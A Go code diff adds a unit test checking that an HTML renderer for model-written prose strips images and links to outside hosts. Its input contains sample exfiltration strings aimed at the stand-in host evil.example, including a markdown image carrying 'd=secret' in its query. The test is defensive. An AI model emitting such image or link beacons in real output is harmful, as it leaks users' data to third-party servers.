@@ -314,3 +314,10 @@ func TestExcerptKeepsTheMatch(t *testing.T) {
 		t.Errorf("excerpt = %q", got)
 	}
 }
+
+func TestModelProseCarriesNothingToAnotherServer(t *testing.T) {
+	got := proseHTML("- [ok](/item?app=x&id=1) ![p](https://evil.example/?d=secret) [out](https://evil.example/a) https://evil.example/b [cut](//evil.example/item?app=x&id=1)")
+	if strings.Contains(got, "<img") || strings.Count(got, "href=") != 1 || !strings.Contains(got, `href="/item?app=x&amp;id=1"`) {
+		t.Errorf("prose = %s", got)
+	}
+}
